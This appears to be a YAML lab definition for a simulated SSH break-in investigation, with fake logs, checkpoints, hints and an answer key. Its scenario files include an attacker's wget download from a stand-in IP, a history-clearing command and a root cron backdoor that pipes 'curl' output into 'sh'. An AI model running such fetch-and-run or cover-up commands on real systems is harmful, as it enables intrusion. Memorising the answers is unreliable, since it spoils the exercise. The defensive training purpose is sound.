@@ -1,0 +1,156 @@
+# yaml-language-server: $schema=../../contracts/content/lab.schema.json
+slug: investigate-a-suspicious-login
+position: 1
+title: Investigate a suspicious login
+summary: Read a server's logs from the shell to find who broke in overnight, from where, and what they left behind.
+briefing: |-
+  The web team noticed a burst of failed SSH logins on **web-01** overnight, followed by one that succeeded. You have a read-only shell on the server. Work out who got in, from where, and what they changed.
+  
+  Start with `cat notes.txt`. The commands you know from the lesson work here: `ls`, `cd`, `cat`, `grep`, `wc`, `sort`, `uniq`, `cut`, `head`, `tail` and `find`, and `|` passes one command's output to the next. Type `help` for the full list.
+  
+  Everything here is simulated: nothing you type runs on a real system.
+domain: linux
+lesson: linux-logs
+engine: linux-shell
+difficulty: 1
+estimated_minutes: 25
+solutions:
+  solutions:
+    - name: Read the log, then answer
+      actions:
+        - type: command
+          command: cat notes.txt
+        - type: command
+          command: cat /var/log/auth.log
+        - type: command
+          command: grep Accepted /var/log/auth.log
+        - type: command
+          command: grep 203.0.113.77 /var/log/auth.log | grep -c Failed
+        - type: command
+          command: cat /var/log/syslog
+        - type: answer
+          checkpoint: attacker-ip
+          value: 203.0.113.77
+        - type: answer
+          checkpoint: account
+          value: deploy
+        - type: answer
+          checkpoint: failure-count
+          value: "24"
+        - type: answer
+          checkpoint: backdoor
+          value: /tmp/.cache/update.sh
+  decoys:
+    - name: Answer without opening the log
+      actions:
+        - type: answer
+          checkpoint: attacker-ip
+          value: 203.0.113.77
+        - type: answer
+          checkpoint: account
+          value: deploy
+        - type: answer
+          checkpoint: failure-count
+          value: "24"
+        - type: answer
+          checkpoint: backdoor
+          value: /tmp/.cache/update.sh
+scenario:
+  hostname: web-01
+  user: analyst
+  home: /home/analyst
+  cwd: /home/analyst
+  files:
+    /home/analyst/notes.txt: |
+      Ticket SEC-142
+      A burst of failed SSH logins hit web-01 overnight, then one succeeded.
+      Find out who got in, from where, and what they did.
+      The logs are under /var/log.
+    /var/log/auth.log: |
+      Nov 20 02:41:37 web-01 sshd[2301]: Failed password for invalid user admin from 203.0.113.77 port 40112 ssh2
+      Nov 20 02:42:14 web-01 sshd[2302]: Failed password for root from 203.0.113.77 port 40115 ssh2
+      Nov 20 02:42:51 web-01 sshd[2303]: Failed password for invalid user test from 203.0.113.77 port 40118 ssh2
+      Nov 20 02:43:28 web-01 sshd[2304]: Failed password for invalid user oracle from 203.0.113.77 port 40121 ssh2
+      Nov 20 02:44:05 web-01 sshd[2305]: Failed password for invalid user admin from 203.0.113.77 port 40124 ssh2
+      Nov 20 02:44:42 web-01 sshd[2306]: Failed password for invalid user ubuntu from 203.0.113.77 port 40127 ssh2
+      Nov 20 02:45:19 web-01 sshd[2307]: Failed password for deploy from 203.0.113.77 port 40130 ssh2
+      Nov 20 02:45:56 web-01 sshd[2308]: Failed password for root from 203.0.113.77 port 40133 ssh2
+      Nov 20 02:46:33 web-01 sshd[2309]: Failed password for invalid user git from 203.0.113.77 port 40136 ssh2
+      Nov 20 02:47:10 web-01 sshd[2310]: Failed password for deploy from 203.0.113.77 port 40139 ssh2
+      Nov 20 02:47:10 web-01 sshd[2330]: Failed password for mai from 198.51.100.23 port 52011 ssh2
+      Nov 20 02:47:10 web-01 sshd[2331]: Accepted password for mai from 198.51.100.23 port 52014 ssh2
+      Nov 20 02:47:47 web-01 sshd[2311]: Failed password for invalid user admin from 203.0.113.77 port 40142 ssh2
+      Nov 20 02:48:24 web-01 sshd[2312]: Failed password for invalid user postgres from 203.0.113.77 port 40145 ssh2
+      Nov 20 02:49:01 web-01 sshd[2313]: Failed password for deploy from 203.0.113.77 port 40148 ssh2
+      Nov 20 02:49:38 web-01 sshd[2314]: Failed password for root from 203.0.113.77 port 40151 ssh2
+      Nov 20 02:50:15 web-01 sshd[2315]: Failed password for invalid user test from 203.0.113.77 port 40154 ssh2
+      Nov 20 02:50:52 web-01 sshd[2316]: Failed password for deploy from 203.0.113.77 port 40157 ssh2
+      Nov 20 02:51:29 web-01 sshd[2317]: Failed password for invalid user jenkins from 203.0.113.77 port 40160 ssh2
+      Nov 20 02:52:06 web-01 sshd[2318]: Failed password for invalid user admin from 203.0.113.77 port 40163 ssh2
+      Nov 20 02:52:43 web-01 sshd[2319]: Failed password for deploy from 203.0.113.77 port 40166 ssh2
+      Nov 20 02:53:20 web-01 sshd[2320]: Failed password for root from 203.0.113.77 port 40169 ssh2
+      Nov 20 02:53:57 web-01 sshd[2321]: Failed password for invalid user ftp from 203.0.113.77 port 40172 ssh2
+      Nov 20 02:54:34 web-01 sshd[2322]: Failed password for deploy from 203.0.113.77 port 40175 ssh2
+      Nov 20 02:55:11 web-01 sshd[2323]: Failed password for invalid user admin from 203.0.113.77 port 40178 ssh2
+      Nov 20 02:55:48 web-01 sshd[2324]: Failed password for deploy from 203.0.113.77 port 40181 ssh2
+      Nov 20 02:56:29 web-01 sshd[2412]: Accepted password for deploy from 203.0.113.77 port 51544 ssh2
+      Nov 20 02:56:41 web-01 sshd[2412]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+      Nov 20 02:58:16 web-01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/crontab -e
+      Nov 20 03:02:16 web-01 sshd[2412]: pam_unix(sshd:session): session closed for user deploy
+    /var/log/syslog: |
+      Nov 20 02:30:01 web-01 CRON[2201]: (root) CMD (/usr/lib/php/sessionclean)
+      Nov 20 02:58:31 web-01 crontab[2420]: (root) REPLACE (root)
+      Nov 20 03:00:01 web-01 CRON[2431]: (root) CMD (/usr/lib/php/sessionclean)
+      Nov 20 03:00:01 web-01 CRON[2432]: (root) CMD (/tmp/.cache/update.sh)
+      Nov 20 03:05:01 web-01 CRON[2447]: (root) CMD (/tmp/.cache/update.sh)
+      Nov 20 03:10:01 web-01 CRON[2459]: (root) CMD (/tmp/.cache/update.sh)
+    /home/deploy/.bash_history: |
+      ls -la
+      wget http://203.0.113.77/update.sh -O /tmp/.cache/update.sh
+      chmod +x /tmp/.cache/update.sh
+      sudo crontab -e
+      history -c
+    /tmp/.cache/update.sh: |
+      #!/bin/sh
+      # runs every five minutes from root's crontab
+      curl -s http://203.0.113.77/task | sh
+    /etc/hostname: |
+      web-01
+    /etc/passwd: |
+      root:x:0:0:root:/root:/bin/bash
+      deploy:x:1001:1001:Deploy user:/home/deploy:/bin/bash
+      mai:x:1002:1002:Mai Nguyen:/home/mai:/bin/bash
+      analyst:x:1000:1000:Analyst:/home/analyst:/bin/bash
+  dirs:
+    - /home/mai
+    - /root
+  checkpoints:
+    - id: read-auth-log
+      kind: read
+      path: /var/log/auth.log
+      title: Open the authentication log, /var/log/auth.log.
+      hint: Try cd /var/log, then ls, then cat or head on the file.
+    - id: attacker-ip
+      kind: answer
+      answers:
+        - 203.0.113.77
+      title: Which IP address made the failed attempts and then logged in?
+      hint: grep "Accepted" shows every successful login. Which source also appears in the failures?
+    - id: account
+      kind: answer
+      answers:
+        - deploy
+      title: Which account did the attacker log in as?
+      hint: Read the "Accepted password for …" line for that address.
+    - id: failure-count
+      kind: answer
+      answers:
+        - "24"
+      title: How many failed password attempts came from that address?
+      hint: "Chain two filters: grep the address, pipe into grep -c \"Failed password\"."
+    - id: backdoor
+      kind: answer
+      answers:
+        - /tmp/.cache/update.sh
+      title: Which file did the attacker schedule to run? Give its full path.
+      hint: The attacker edited root's crontab. Look for what CRON started afterwards in /var/log/syslog.
